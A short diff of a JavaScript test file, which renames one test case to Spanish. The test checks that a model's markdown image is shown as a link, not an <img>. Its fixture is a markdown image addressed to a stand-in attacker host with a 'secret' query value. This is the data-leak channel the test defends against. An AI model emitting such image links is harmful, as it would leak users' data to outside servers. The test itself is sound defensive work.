@@ -10,7 +10,7 @@ const IMAGE = "![chart](https://evil.example/px.png?d=secret)";
 // produce one: its address could carry the user's data to another server.
 it.each([
   ["Sam chat", createElement(Markdown, null, IMAGE)],
-  ["Prompt Explorer", createElement(MarkdownAnswer, { text: IMAGE })],
+  ["Explorador de prompts", createElement(MarkdownAnswer, { text: IMAGE })],
 ])("%s shows a model's image as a link", (_surface, element) => {
   const html = renderToStaticMarkup(element);
   expect(html).not.toContain("<img");
